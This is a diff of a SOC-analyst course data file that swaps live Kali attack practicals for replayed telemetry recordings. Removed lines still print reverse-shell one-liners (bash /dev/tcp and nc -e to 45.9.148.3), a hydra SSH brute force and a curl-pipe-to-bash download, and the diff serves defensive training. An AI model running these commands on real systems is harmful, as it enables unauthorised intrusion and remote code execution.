@@ -33,7 +33,7 @@ window.COURSE = {
         ]),
         L("The tool list, in install order", "Reading", 7, [
           { p: "You install eight things across the whole course, and only two of them in the first week: VirtualBox and Splunk Enterprise Free." },
-          { ul: ["M1: VirtualBox, Splunk Free, Ubuntu Server, Kali, Windows 11 evaluation.", "M2: Sysmon with the SwiftOnSecurity config.", "M4 and M11: Wireshark.", "M7: Wazuh all-in-one.", "M9: Sigma and sigmatools.", "M10 and M15: free accounts on VirusTotal, urlscan.io and Hybrid Analysis."] },
+          { ul: ["M1: VirtualBox, Splunk Free, Ubuntu Server, Windows 11 evaluation.", "M2: Sysmon with the SwiftOnSecurity config.", "M4 and M11: Wireshark.", "M7: Wazuh all-in-one.", "M9: Sigma and sigmatools.", "M10 and M15: free accounts on VirusTotal, urlscan.io and Hybrid Analysis."] },
           { p: "Nothing on that list costs money. Splunk Free caps you at 500 MB a day and no alerting, which is exactly enough for search practice, and Wazuh is the thing that actually alerts on your laptop." }
         ]),
         L("Take the diagnostic", "Practice", 20, [
@@ -85,15 +85,15 @@ window.COURSE = {
           { p: "Two metrics you will hear constantly: MTTD, mean time to detect, and MTTR, mean time to respond. Both are measured from the moment the event happened, not from the moment the alert fired, which is why collection latency matters so much." }
         ]),
         L("Build the lab", "Practice", 20, [
-          { p: "Four machines: an Ubuntu Server for the SIEM work later, a Kali box as the attacker, a Windows 11 evaluation as the victim, and your own laptop as the analyst station. All of it inside VirtualBox, all of it on a host-only network." },
-          { p: "Host-only means the VMs can talk to each other and to your laptop, and cannot reach the internet. That single setting is what makes the attack practicals safe to run." },
+          { p: "Three machines: an Ubuntu Server for the SIEM work later, a Windows 11 evaluation as the endpoint you monitor, and your own laptop as the analyst station. All of it inside VirtualBox, all of it on a host-only network." },
+          { p: "Host-only means the VMs can talk to each other and to your laptop, and cannot reach the internet. That single setting is what keeps a lab a lab: nothing you run in here can reach a system you do not own." },
           { code: "# in VirtualBox, for every VM:\nSettings > Network > Adapter 1 > Attached to: Host-only Adapter\n\n# then, before you do anything else:\nMachine > Take Snapshot > name it 'clean'" },
-          { callout: { eyebrow: "Snapshot before anything", p: "A clean snapshot is the difference between a broken lab and a broken evening. Take one now, and again before every practical that attacks something." } }
+          { callout: { eyebrow: "Snapshot before anything", p: "A clean snapshot is the difference between a broken lab and a broken evening. Take one now, and again before every practical that changes the lab." } }
         ]),
         L("Prove the lab is isolated", "Practice", 8, [
           { p: "Before you trust the lab, prove it cannot reach the internet. From inside each VM, try to resolve a name and ping an outside address." },
           { code: "$ ping -c 2 8.8.8.8\nconnect: Network is unreachable\n\n$ nslookup example.com\n;; connection timed out; no servers could be reached" },
-          { p: "Unreachable is the correct answer. If you get replies, the VM is on NAT or bridged, and you are one accidental click from attacking something you do not own." }
+          { p: "Unreachable is the correct answer. If you get replies, the VM is on NAT or bridged, and anything you run in here could reach a system you do not own." }
         ]),
         L("Your own logs in Splunk", "Practice", 15, [
           { p: "This is the day-one win. Install Splunk Enterprise Free on the Windows host, add the local Windows event log as an input, then search for the logons you made on your own machine in the last hour." },
@@ -112,12 +112,12 @@ window.COURSE = {
         brief: "VirtualBox, three VMs, a host-only network and a clean snapshot. Then Splunk on the host, your own Security log onboarded, and one search that finds the logons you just made.",
         steps: [
           { t: "Install VirtualBox and create the host-only network", s: "File > Host Network Manager" },
-          { t: "Build the three VMs", s: "Ubuntu Server, Kali, Windows 11 eval" },
+          { t: "Build the two VMs", s: "Ubuntu Server, Windows 11 eval" },
           { t: "Prove isolation, then snapshot", s: "No internet from inside any VM" },
           { t: "Install Splunk Free on the Windows host", s: "500 MB a day, no licence key" },
           { t: "Onboard the Security log and run the search", s: "4624 by user and logon type" }
         ],
-        terminal: "$ VBoxManage list vms\n\"ubuntu-server\"  {a91f...}\n\"kali\"           {b02c...}\n\"win11-victim\"   {c13d...}\n\n$ VBoxManage list hostonlyifs | findstr /i \"Name IPAddress\"\nName:            VirtualBox Host-Only Ethernet Adapter\nIPAddress:       192.168.56.1\n\n# inside each VM, after setting the host-only adapter:\n$ ping -c 2 8.8.8.8\nconnect: Network is unreachable        <-- correct\n\n# then in Splunk, on the host:\nindex=main source=\"WinEventLog:Security\" EventCode=4624\n| stats count by Account_Name, Logon_Type\n| sort -count",
+        terminal: "$ VBoxManage list vms\n\"ubuntu-server\"  {a91f...}\n\"ubuntu-siem\"    {b02c...}\n\"win11-victim\"   {c13d...}\n\n$ VBoxManage list hostonlyifs | findstr /i \"Name IPAddress\"\nName:            VirtualBox Host-Only Ethernet Adapter\nIPAddress:       192.168.56.1\n\n# inside each VM, after setting the host-only adapter:\n$ ping -c 2 8.8.8.8\nconnect: Network is unreachable        <-- correct\n\n# then in Splunk, on the host:\nindex=main source=\"WinEventLog:Security\" EventCode=4624\n| stats count by Account_Name, Logon_Type\n| sort -count",
         good: "A VM list with three machines on the host-only adapter, a snapshot called clean, and a Splunk search that returns your own logons with a logon type you can explain. Screenshot the search, keep the query in your notes.",
         hint: "If Splunk shows no results, check the input is pointing at the Security channel and that you are searching the right index. Nine times out of ten it is the index."
       },
@@ -127,7 +127,7 @@ window.COURSE = {
           { cat: "SOC basics", q: "What is the main job of an L1 analyst?", opts: ["Writing detection rules", "Triaging the alert queue and deciding true or false positive", "Managing firewalls", "Reverse engineering malware"], a: 1, why: "L1 owns the queue: decide, document, escalate or close. Rules are detection engineering, firewalls are network ops." },
           { cat: "SOC basics", q: "Which pair of metrics does a SOC usually report to management?", opts: ["MTTD and MTTR", "CPU and RAM", "Alerts and tickets", "CVSS and EPSS"], a: 0, why: "Mean time to detect and mean time to respond. Both are measured from when the event happened, not when the alert fired." },
           { cat: "Tickets", q: "A triage note is finished when...", opts: ["the alert is closed", "the manager signs it off", "someone who was not there can understand and reproduce it", "the severity is set to critical"], a: 2, why: "The note is the product. If it cannot be picked up cold, it is not done." },
-          { cat: "Lab", q: "Why does every attack practical run on a host-only adapter?", opts: ["It is faster", "The VMs cannot reach the internet or anything you do not own", "It saves disk space", "It avoids licence checks"], a: 1, why: "Host-only isolates the lab. If a VM can reach the internet, an attack practical becomes a real attack." },
+          { cat: "Lab", q: "Why does every lab practical run on a host-only adapter?", opts: ["It is faster", "The VMs cannot reach the internet or anything you do not own", "It saves disk space", "It avoids licence checks"], a: 1, why: "Host-only isolates the lab. If a VM can reach the internet, work in the lab can touch systems you do not own." },
           { cat: "Lab", q: "When should you take the clean snapshot?", opts: ["After installing all the tools", "Before installing anything, and again before each attack", "Only when something breaks", "Never, snapshots waste disk"], a: 1, why: "Snapshot before you touch it. Rolling back to a known-good state is the whole point." },
           { cat: "Splunk", q: "A firewall sends logs every 15 minutes, but your detection needs them within 60 seconds. What is the problem?", opts: ["The detection rule is too slow", "Collection latency, not detection logic", "The firewall clock is wrong", "Nothing, the SIEM reorders events"], a: 1, why: "Detection cannot be faster than collection. This is the same lesson the whole course keeps returning to." },
           { cat: "Windows", q: "Which event ID records a successful logon?", opts: ["4625", "4624", "4688", "7045"], a: 1, why: "4624 is success, 4625 is failure, 4688 is a new process, 7045 is a new service." },
@@ -501,7 +501,7 @@ window.COURSE = {
           { p: "Wazuh is four pieces, and knowing which piece does what saves hours of confusion. The <strong>agent</strong> runs on the endpoint, reads its logs and watches its files. The <strong>manager</strong> receives, decodes and applies rules. The <strong>indexer</strong> stores the alerts. The <strong>dashboard</strong> is the web interface over the indexer." },
           { p: "The all-in-one install puts all four on one VM, which is why it wants 4 vCPU and 8 GB. On your laptop that is the biggest single consumer in the course, so it gets the Ubuntu VM and nothing else runs there during the practical." },
           { code: "# the pieces, and what breaks when each is down\nagent   down -> no data from that host, dashboard shows a disconnected agent\nmanager down -> agents queue and replay, no new alerts\nindexer down -> alerts exist but nothing is searchable\ndashboard down -> data is fine, you just cannot see it" },
-          { callout: { eyebrow: "Sizing note", p: "8 GB for Wazuh, 4 GB for the Windows VM, 2 GB for Kali is 14 GB and will crawl. Run the agent on your real Windows host instead of a Windows VM, and boot Kali only when attacking." } }
+          { callout: { eyebrow: "Sizing note", p: "8 GB for Wazuh and 4 GB for the Windows VM is 12 GB and will crawl. Run the agent on your real Windows host instead of a Windows VM, and keep the Windows VM powered off while the SIEM indexes." } }
         ]),
         L("Decoders and rules", "Reading", 12, [
           { p: "A <strong>decoder</strong> turns a log line into fields. A <strong>rule</strong> decides whether those fields mean something, and at what level. Two stages, in that order, and a rule cannot fire on a field the decoder never produced." },
@@ -671,13 +671,13 @@ window.COURSE = {
           { p: "That is also how a detection engineer's portfolio looks, which is worth remembering when you build one in M22." }
         ]),
         L("Write and prove three rules", "Practice", 25, [
-          { p: "Three rules, each written as Sigma, converted to SPL and to Wazuh XML, and each proven to fire using an Atomic Red Team test inside your lab." },
+          { p: "Three rules, each written as Sigma, converted to SPL and to Wazuh XML, and each proven to fire against a supplied telemetry sample: the course ships recorded events for encoded PowerShell from a document process, a new service installed on a workstation, and a cron entry that downloads and executes." },
           { ul: ["Encoded PowerShell from a document process.", "A new service installed on a workstation.", "A cron entry that downloads and executes."] },
-          { p: "For each one, record: the behaviour, the data source, the converted queries, the atomic test you ran, the alert it produced, and one false positive you then tuned away." },
+          { p: "For each one, record: the behaviour, the data source, the converted queries, the sample events you replayed, the alert it produced, and one false positive you then tuned away." },
           { callout: { eyebrow: "Why this is the module that gets you hired", p: "Anyone can write a query. Proving a rule fires, then tuning it, is the thing that separates a detection engineer from someone who reads about detections." } }
         ])
       ],
-      practical: { slug: "sigma-rules", title: "Three rules, proven", min: 90, xp: 220, brief: "Write Sigma rules for encoded PowerShell, a new service and a suspicious cron, convert each to SPL and Wazuh, run the matching Atomic Red Team test, prove each fires, then tune one to remove a false positive.", steps: [{ t: "Write three Sigma rules", s: "One per behaviour" }, { t: "Convert to SPL and XML", s: "sigmac or pySigma" }, { t: "Run the matching atomics", s: "Inside the lab only" }, { t: "Tune one down", s: "Remove a false positive" }] },
+      practical: { slug: "sigma-rules", title: "Three rules, proven", min: 90, xp: 220, brief: "Write Sigma rules for encoded PowerShell, a new service and a suspicious cron, convert each to SPL and Wazuh, prove each fires against the supplied telemetry samples, then tune one to remove a false positive.", steps: [{ t: "Write three Sigma rules", s: "One per behaviour" }, { t: "Convert to SPL and XML", s: "sigmac or pySigma" }, { t: "Prove each fires", s: "Supplied samples" }, { t: "Tune one down", s: "Remove a false positive" }] },
       test: {
         count: 10, pass: 80,
         questions: [
@@ -874,12 +874,12 @@ window.COURSE = {
           { code: "# the three baselines, in SPL\nindex=web | timechart span=5m count by host\nindex=web | top limit=20 path\nindex=web | top limit=10 user_agent" },
           { p: "Once you have them, the anomalies jump: a path that has never been requested, a user agent that is not a browser, a host that triples its request rate at 3am." }
         ]),
-        L("Parse your own web log", "Practice", 20, [
-          { p: "Stand up DVWA or Juice Shop in a container, attack it from Kali, then find the attack window in the access log and build the SPL that surfaces both the attack and the webshell hits." },
+        L("Parse a web log end to end", "Practice", 20, [
+          { p: "The module ships a web access log from a real-looking intrusion: scanner noise first, then the SQLi attempts, then a webshell uploaded through a legitimate feature and used as a console. Read it, find the window, and write the SPL." },
           { p: "The artefact is a query you could hand to a colleague: one that shows the attack requests and the successful ones in the same result." }
         ])
       ],
-      practical: { slug: "web-log-hunt", title: "Find the attack window", min: 80, xp: 200, brief: "Parse a web log you generated against DVWA or Juice Shop, find the attack window, and build the SPL that surfaces both the attack and the webshell hits.", steps: [{ t: "Stand up the target", s: "DVWA in a container" }, { t: "Attack it", s: "SQLi, then a shell" }, { t: "Find the window", s: "In the access log" }, { t: "Write the SPL", s: "Attack plus shell hits" }] },
+      practical: { slug: "web-log-hunt", title: "Find the attack window", min: 80, xp: 200, brief: "Parse the supplied web access log, find the attack window, and build the SPL that surfaces both the attack requests and the webshell hits.", steps: [{ t: "Open the supplied log", s: "Staged access log" }, { t: "Find the window", s: "Scan, then exploitation" }, { t: "Write the SPL", s: "Attack plus shell hits" }, { t: "Explain the verdict", s: "One paragraph" }] },
       test: {
         count: 10, pass: 80,
         questions: [
@@ -950,13 +950,13 @@ window.COURSE = {
           { p: "Read it as sentences: at 09:14 a logon; at 09:15 a document opened; at 09:15:06 a shell spawned from the document; at 09:15:09 that shell connected out. Four events, one story, and every one of them is defensible." },
           { callout: { eyebrow: "What makes a good timeline", p: "Every line has a time, a host, an actor and an action. If a line is missing one of those, you cannot use it in a report." } }
         ]),
-        L("Eight atomics, eight detections", "Practice", 30, [
-          { p: "Run eight Atomic Red Team techniques in the Windows VM, catch each one in Wazuh and Splunk, then build the timeline and answer 'what happened, in what order'." },
+        L("Eight techniques, one timeline", "Practice", 30, [
+          { p: "The module ships recordings of eight techniques, already executed on a Windows host: the Sysmon and Security events for each one. Replay them into Wazuh and Splunk, catch each in the data, then build the timeline and answer 'what happened, in what order'." },
           { ul: ["T1059.001 encoded PowerShell", "T1547.001 Run key", "T1543.003 new service", "T1053.005 scheduled task", "T1003.001 LSASS access", "T1021.002 SMB admin share", "T1055 process injection", "T1071 C2 over HTTPS"] },
-          { p: "Snapshot before you start and after each technique, so you can prove which alert came from which action. That discipline is what turns a lab into evidence." }
+          { p: "Work one recording at a time and note which alert came from which behaviour. That discipline is what turns a lab into evidence." }
         ])
       ],
-      practical: { slug: "windows-timeline", title: "Eight techniques, one timeline", min: 90, xp: 240, brief: "Run eight Atomic Red Team techniques in the Windows VM, catch every one in Wazuh and Splunk, build the timeline, then answer what happened, in what order.", steps: [{ t: "Snapshot first", s: "Always" }, { t: "Run eight atomics", s: "One at a time" }, { t: "Catch each one", s: "Wazuh and Splunk" }, { t: "Build the timeline", s: "Then explain it" }] },
+      practical: { slug: "windows-timeline", title: "Eight techniques, one timeline", min: 90, xp: 240, brief: "Replay eight recorded techniques into Wazuh and Splunk, catch every one in the data, build the timeline, then answer what happened, in what order.", steps: [{ t: "Snapshot first", s: "Always" }, { t: "Replay the recordings", s: "One at a time" }, { t: "Catch each one", s: "Wazuh and Splunk" }, { t: "Build the timeline", s: "Then explain it" }] },
       test: {
         count: 10, pass: 80,
         questions: [
@@ -977,8 +977,8 @@ window.COURSE = {
     {
       num: 14, id: "m14", slug: "linux-intrusion", phase: 3, hours: 10,
       title: "Linux intrusion triage",
-      blurb: "Brute force to persistence, then a live attack from Kali that you detect yourself.",
-      soccer: "You reconstruct a log bundle blind first, then live. That order matters.",
+      blurb: "Brute force to persistence, reconstructed from staged Linux logs and detected across three sources.",
+      soccer: "You reconstruct a log bundle blind first, then check it against the full dataset. That order matters.",
       lessons: [
         L("SSH brute force vs a successful login", "Reading", 11, [
           { p: "The same three lines from M3, now as an investigation. Failures, then a success, then what the session did. The verdict depends on whether the success was a real user at a real time." },
@@ -997,7 +997,7 @@ window.COURSE = {
         ]),
         L("Reverse shells", "Reading", 11, [
           { p: "A reverse shell makes the victim connect out to the attacker, which defeats inbound firewalls. The signature is a process making an outbound connection to a high port on an unfamiliar address." },
-          { code: "# the classics\nbash -i >& /dev/tcp/45.9.148.3/4444 0>&1\nnc -e /bin/sh 45.9.148.3 4444\npython3 -c 'import socket,subprocess,os;...'\n# and the process tree that gives it away: nginx or www-data spawning bash" },
+          { code: "# what the logs show, not what the payload says\n# the process tree: a web user spawning a shell\nwww-data 1234  1  /bin/bash -i        parent: nginx\n# and the connection it opened\nCONNECT 45.9.148.3:4444  pid=1234  bytes_out=1820\n# auditd, if you have execve auditing on\ntype=EXECVE argc=3 a0=\"bash\" a1=\"-i\"" },
           { p: "Detect on the parent. A web server user spawning a shell is the alert; the connection itself may be encrypted or short-lived." }
         ]),
         L("Web shells on Linux", "Reading", 10, [
@@ -1014,12 +1014,12 @@ window.COURSE = {
           { p: "Containers add a layer: the host kernel is shared, so a container escape is a host compromise. For triage, three questions: was the container privileged, was it running as root, and did it mount the host filesystem." },
           { p: "The logs you want are the runtime's (docker or containerd), the application's inside the container, and the host's audit log for container start and exec events." }
         ]),
-        L("Attack and detect", "Practice", 25, [
-          { p: "Reconstruct a log bundle blind first, then run the same attack live from Kali and detect it in Wazuh, auth.log and auditd." },
-          { p: "Blind first matters: it is what a real ticket looks like, where you have logs and no context. The live run is what proves you can catch it next time." }
+        L("Two passes on the same intrusion", "Practice", 25, [
+          { p: "Reconstruct the supplied log bundle blind first, with only the logs and no context, then check it against the full dataset that includes the alerts your rules produced." },
+          { p: "Blind first matters: it is what a real ticket looks like. The second pass is what shows you which of your rules fired, and which of them should have." }
         ])
       ],
-      practical: { slug: "linux-live", title: "Blind first, then live", min: 80, xp: 200, brief: "A log bundle to reconstruct blind, then the same attack run live from Kali and detected in Wazuh, auth.log and auditd.", steps: [{ t: "Reconstruct blind", s: "Log bundle only" }, { t: "Compare with the answer", s: "What you missed" }, { t: "Run it live", s: "Kali to Ubuntu" }, { t: "Detect it", s: "Three sources" }] },
+      practical: { slug: "linux-live", title: "Blind first, then the full dataset", min: 80, xp: 200, brief: "A log bundle to reconstruct blind, then the same intrusion checked against the full dataset and detected in Wazuh, auth.log and auditd.", steps: [{ t: "Reconstruct blind", s: "Log bundle only" }, { t: "Compare with the answer", s: "What you missed" }, { t: "Detect in three sources", s: "Wazuh, auth, auditd" }, { t: "Write the detections", s: "Rules that fire" }] },
       test: {
         count: 10, pass: 80,
         questions: [
@@ -1244,12 +1244,12 @@ window.COURSE = {
           { ul: ["<strong>Persistence</strong>: scheduled tasks, services, run keys, cron, systemd units, WMI subscriptions.", "<strong>Credentials</strong>: LSASS access, kerberoasting, dumped browser stores, SSH keys in home directories.", "<strong>Lateral movement</strong>: new admin sessions, SMB to hosts a user never touches, PsExec-style service creation.", "<strong>Exfiltration</strong>: outbound volume to a single host, DNS to a domain registered last month, uploads at 3am."] },
           { p: "The output of an assume-breach hunt is a list of things you cannot explain, each with an owner to ask. Unexplained is the finding. Malicious is only one of the reasons a thing is unexplained." }
         ]),
-        L("Atomic Red Team and Caldera", "Reading", 11, [
-          { p: "A hunt you have never tested is a guess about your own coverage. Purple teaming closes that loop: run the technique, watch whether your hunt or detection fires, and fix whichever end is wrong." },
-          { p: "Atomic Red Team gives you one small test per technique. You run it on a lab host you own, then check whether your hunt query found it. If the query misses, the query is wrong. If the query catches it but no alert fired, your detection pipeline is wrong." },
-          { code: "# run one atomic test for scheduled task persistence\nInvoke-AtomicTest T1053.005 -TestNumbers 1 -ShowDetailsBrief\nInvoke-AtomicTest T1053.005 -TestNumbers 1\n\n# then clean up after yourself\nInvoke-AtomicTest T1053.005 -TestNumbers 1 -Cleanup" },
-          { p: "Caldera is the heavier option: an agent on the host, a chain of techniques run as an operation, and a report of what executed. Use Caldera when you want to test a sequence, Atomic when you want to test one step. Never run either outside your own lab, and always run the cleanup." },
-          { callout: { eyebrow: "Scope", p: "Every purple-team test needs a written scope, a host you own, and a cleanup step. An atomic test run on a production host is an incident you caused." } }
+        L("How purple teams verify coverage", "Reading", 11, [
+          { p: "A hunt you have never tested is a guess about your own coverage. Purple teaming closes that loop: the red side runs one known technique, the blue side checks whether the hunt or the detection fires, and whichever end is wrong gets fixed." },
+          { p: "Teams do that with technique-emulation tools such as Atomic Red Team, which runs one small test per technique, or Caldera, which runs a chain of them as an operation. In a real SOC it happens on a dedicated range, under a written scope, with a cleanup step, never on a production host." },
+          { code: "# what the blue side gets from a purple-team run\nT1053.005 scheduled task\n  executed   10:02:14 on LAB-WIN-01\n  telemetry  Sysmon 1 (schtasks.exe /create), Security 4698\n  hunt found it?        yes / no\n  detection fired?      yes / no\n  gap to close:         rule keyed on a task name we never see" },
+          { p: "This course does the verification half against supplied recordings: the same techniques, already executed, with their telemetry shipped as data you can search. You get the loop, and the method that goes with it, without scripting an attack." },
+          { callout: { eyebrow: "Scope", p: "Every purple-team run needs a written scope, a range you own, and a cleanup step. On a public course site the red half is described, not scripted." } }
         ]),
         L("Writing a hunt report", "Reading", 10, [
           { p: "The report is the deliverable, not the search. Someone who was not there has to be able to repeat your work, judge your conclusion, and decide what to build next." },
@@ -1263,11 +1263,11 @@ window.COURSE = {
         ]),
         L("Run the hunt", "Practice", 25, [
           { p: "Hypothesis: persistence via scheduled tasks in the last seven days. Hunt it across Sysmon and Security logs, and write down both results: what you found and what you looked at that came back empty." },
-          { p: "Then run the technique in your lab with Atomic Red Team, and check your hunt finds your own test. If it does not, fix the query until it does. That loop is the whole skill." },
+          { p: "Then verify it: replay the supplied recording of the technique, a scheduled task created with a random name pointing at a user-writable path, and check that your hunt finds it. If it does not, fix the query until it does. That loop is the whole skill." },
           { p: "Deliverable is a one-page hunt report with the queries attached." }
         ])
       ],
-      practical: { slug: "hunt", title: "Persistence via scheduled tasks", min: 70, xp: 180, brief: "Hunt the hypothesis: persistence via scheduled tasks in the last seven days. Document the negative and positive results, then run the technique and prove your hunt catches it.", steps: [{ t: "Write the hypothesis", s: "One sentence" }, { t: "Hunt it", s: "All log sources" }, { t: "Document both results", s: "Negative counts" }, { t: "Prove it catches", s: "Run the technique" }] },
+      practical: { slug: "hunt", title: "Persistence via scheduled tasks", min: 70, xp: 180, brief: "Hunt the hypothesis: persistence via scheduled tasks in the last seven days. Document the negative and positive results, then replay the supplied recording of the technique and prove your hunt catches it.", steps: [{ t: "Write the hypothesis", s: "One sentence" }, { t: "Hunt it", s: "All log sources" }, { t: "Document both results", s: "Negative counts" }, { t: "Verify it catches", s: "Supplied recording" }] },
       test: {
         count: 10, pass: 80,
         questions: [
@@ -1275,8 +1275,8 @@ window.COURSE = {
           { cat: "Basics", q: "A hunt finds nothing at all. What is the correct output?", opts: ["No report, nothing happened", "A report stating the hypothesis was not supported, with the queries and counts", "An incident ticket anyway", "A new detection rule for the technique"], a: 1, why: "A negative result with evidence is a real result, and it is repeatable by someone else." },
           { cat: "ATT&CK", q: "How do you use the ATT&CK heat map to pick a hunt?", opts: ["Hunt the techniques with the most public reporting", "Hunt the empty cells that matter for your environment", "Hunt only techniques with existing detections", "Hunt in alphabetical order"], a: 1, why: "Gaps in coverage, weighted by what your estate makes likely, are the hunt menu." },
           { cat: "ATT&CK", q: "An empty cell on the heat map can mean two different things. Which pair?", opts: ["No visibility, or no detection written", "No attacker interest, or no logs", "Old technique, or new technique", "Wrong tool, or wrong team"], a: 0, why: "Missing data and missing rules need different fixes, so label which one you are looking at." },
-          { cat: "Purple team", q: "You run an atomic test and your hunt query misses it. What is wrong?", opts: ["The test is invalid", "The hunt query is wrong", "Atomic Red Team is unreliable", "The host was compromised"], a: 1, why: "The test is the known-good activity. If your query cannot see it, the query is the problem." },
-          { cat: "Purple team", q: "What must accompany any atomic test?", opts: ["A written scope, a host you own, and a cleanup step", "A second analyst", "An internet connection", "A signed change request only"], a: 0, why: "Unscoped technique execution on production is an incident you caused." },
+          { cat: "Purple team", q: "You replay a recorded technique and your hunt query misses it. What is wrong?", opts: ["The test is invalid", "The hunt query is wrong", "Atomic Red Team is unreliable", "The host was compromised"], a: 1, why: "The recording is known-good activity. If your query cannot see it, the query is the problem." },
+          { cat: "Purple team", q: "What must accompany any purple-team run?", opts: ["A written scope, a host you own, and a cleanup step", "A second analyst", "An internet connection", "A signed change request only"], a: 0, why: "Unscoped technique execution on production is an incident you caused." },
           { cat: "Reporting", q: "What does a hunt report need that analysts usually leave out?", opts: ["The tool used", "The queries, the window, and the counts reviewed", "The analyst's opinion of the attacker", "A screenshot of the SIEM"], a: 1, why: "Someone else has to be able to re-run the hunt and reach the same conclusion." },
           { cat: "Reporting", q: "How should the verdict be phrased?", opts: ["Inconclusive but interesting", "True, false, or inconclusive, said plainly", "Requires further investigation", "Suspicious activity detected"], a: 1, why: "Hedged verdicts cannot be acted on. Say which of the three it is." },
           { cat: "Operations", q: "What is the relationship between hunting and monitoring?", opts: ["They are the same job", "Hunts become detections, and monitoring runs them from then on", "Monitoring replaces hunting", "Hunting is only for senior analysts"], a: 1, why: "Every good detection started as a hunt. The loop is how a detection library grows." },
@@ -1380,29 +1380,29 @@ window.COURSE = {
     {
       num: 21, id: "m21", slug: "capstone-b", phase: 5, hours: 10,
       title: "Capstone B: live-fire",
-      blurb: "Attack, detect, triage, respond. Three hours, timed, like a shift.",
-      soccer: "Three hours on the clock. Snapshot first, then go.",
+      blurb: "A staged intrusion replays into your SIEM for three hours. Detect, triage, respond, then write the detection you were missing.",
+      soccer: "Three hours on the clock, staged logs already flowing. Snapshot first, then go.",
       lessons: [
         L("The scenario", "Reading", 10, [
-          { p: "You are the analyst on shift. A Linux web server and a Windows workstation sit in your lab, Wazuh and Splunk are watching both, and someone is going to attack them. You will not be told when." },
-          { p: "Before the clock starts: snapshot both VMs, confirm the agents are reporting, and confirm your alerts actually fire on a known test. An exercise where the detection pipeline was broken the whole time teaches you nothing." },
-          { code: "# confirm the pipeline before you start\n# on the Wazuh manager\ntail -f /var/ossec/logs/alerts/alerts.log\n\n# on the agent\nsudo systemctl status wazuh-agent\n\n# prove an alert arrives\nsudo su - ; id   # triggers a privilege escalation rule on most configs" },
+          { p: "You are the analyst on shift. A Linux web server and a Windows workstation sit in your lab, Wazuh and Splunk are watching both, and the intrusion has already happened. The staged bundle that ships with this module replays it into your SIEM: real-looking events, in the order they occurred, starting the moment you begin." },
+          { p: "Before the clock starts: snapshot both VMs, confirm the agents are reporting, and confirm your alerts fire on the sample event included in the bundle. An exercise where the detection pipeline was broken the whole time teaches you nothing." },
+          { code: "# confirm the pipeline before you start\n# on the Wazuh manager\ntail -f /var/ossec/logs/alerts/alerts.log\n\n# on the agent\nsudo systemctl status wazuh-agent\n\n# prove an alert arrives: replay the sample event shipped with the bundle\nsudo cat samples/alert-check.json >> /var/log/auth.log" },
           { p: "Rules: no hints during the three hours, notes in one file with timestamps, and every action you take recorded as if a colleague will review it. Because they will." }
         ]),
-        L("Timed live-fire", "Practice", 180, [
-          { p: "Attack phase, from Kali: reconnaissance, one initial access, one persistence mechanism, one privilege escalation, one lateral move. Chain them so each step depends on the last, because that is what makes the detection side realistic." },
-          { code: "# a chain, in the order that makes detection interesting\nnmap -sV -p- 10.10.10.20\nhydra -l www-data -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.20\nssh www-data@10.10.10.20\n# on the host\ncrontab -e            # persistence\nsudo -l               # what can this user run\ncurl http://10.10.10.10/tool.sh | bash" },
-          { p: "Then switch sides. Triage what you generated: which alerts fired, which did not, and for the ones that did, was the ticket you would write accurate. Time yourself per alert, because speed under load is the thing being trained." },
-          { p: "Deliberately leave one technique undetected. The gap is the lesson: you now know exactly what to write a detection for, and you can prove it was missing." },
+        L("Three hours on the clock", "Practice", 180, [
+          { p: "The bundle runs on a timer. Events land in the order the intrusion happened, at the pace of a real shift, and you do not know what comes next. Work the queue as it fills, oldest first inside SLA, and keep a running timeline in one file with timestamps." },
+          { code: "# what you will be reading, per host\nindex=wazuh\n| stats count by rule.description, agent.name\n| sort - count\n\nindex=linux_secure \"Accepted password\"\n| stats count by src_ip, user\n| sort - count\n\nindex=wineventlog EventCode=4688\n| stats values(CommandLine) as cmd by ParentProcessName" },
+          { p: "Time yourself per alert. For each one: which rule fired, what the evidence says, and whether the ticket you would write is accurate. Speed under load is the thing being trained, and the timeline is the artefact." },
+          { p: "At least one behaviour in the bundle has no rule that catches it. Finding that gap is the point: you cannot write a detection for something you never noticed." },
           { callout: { eyebrow: "If it breaks", p: "A dead agent or a full disk is part of the exercise. Diagnose it the way you would on shift, and note the time you lost." } }
         ]),
         L("The report and the detection", "Practice", 30, [
-          { p: "Two deliverables. An incident report covering what happened, in what order, what you detected and what you missed. And one new detection rule, written from the technique you did not catch, tested against your own attack." },
-          { code: "# the rule has to be provable\n# before: your attack produced zero alerts\n# after:  the rule fires on your attack and not on a normal day\n\nindex=wazuh rule.id=* \"crontab\"\n| stats count by agent.name, data.srcuser\n| where count > 0" },
+          { p: "Two deliverables. An incident report covering what happened, in what order, what you detected and what you missed. And one new detection rule, written from the behaviour the bundle contained but no rule caught, tested against the same staged data." },
+          { code: "# the rule has to be provable\n# before: the behaviour produced zero alerts\n# after:  the rule fires on the staged data and stays quiet on a normal day\n\nindex=wazuh \"crontab\"\n| stats count by agent.name, data.srcuser\n| where count > 0" },
           { p: "Restore both snapshots when you are done. A lab you cannot reset is a lab you stop using." }
         ])
       ],
-      practical: { slug: "live-fire", title: "Three hours on the clock", min: 210, xp: 400, brief: "Attack from Kali, detect in Wazuh and Splunk, triage, then respond: isolate, block, remove persistence, report. Timed at three hours so it feels like a shift rather than an exercise.", steps: [{ t: "Snapshot", s: "Both VMs" }, { t: "Attack from Kali", s: "Chained techniques" }, { t: "Detect and triage", s: "Under time pressure" }, { t: "Respond and report", s: "Isolate, block, remove" }] },
+      practical: { slug: "live-fire", title: "Three hours on the clock", min: 210, xp: 400, brief: "A staged intrusion replays into Wazuh and Splunk over three hours. Detect it, triage it, respond - isolate, block, document - and write the detection that was missing. Timed so it feels like a shift rather than an exercise.", steps: [{ t: "Snapshot", s: "Both VMs" }, { t: "Start the replay", s: "Staged bundle" }, { t: "Detect and triage", s: "Under time pressure" }, { t: "Respond and report", s: "Isolate, block, write up" }] },
       test: { count: 0, pass: 80, questions: [] }
     },
 
@@ -1430,7 +1430,7 @@ window.COURSE = {
         ]),
         L("CV and LinkedIn from your own practicals", "Reading", 10, [
           { p: "A junior CV has no job to describe, so the practicals are the experience section. Write them as work, with the outcome, not as coursework." },
-          { code: "# weak\nCompleted SOC analyst course. Learned Splunk, Wazuh, MITRE ATT&CK.\n\n# strong\nBuilt a home SOC: Splunk and Wazuh on three VMs, Sysmon and auditd shipped\nin, 14 custom detections mapped to ATT&CK. Investigated a full intrusion on\nSplunk BOTS v3 and produced a timeline, root cause and containment plan.\nRan a timed attack-detect-respond exercise from Kali and wrote the detection\nfor the one technique my rules missed." },
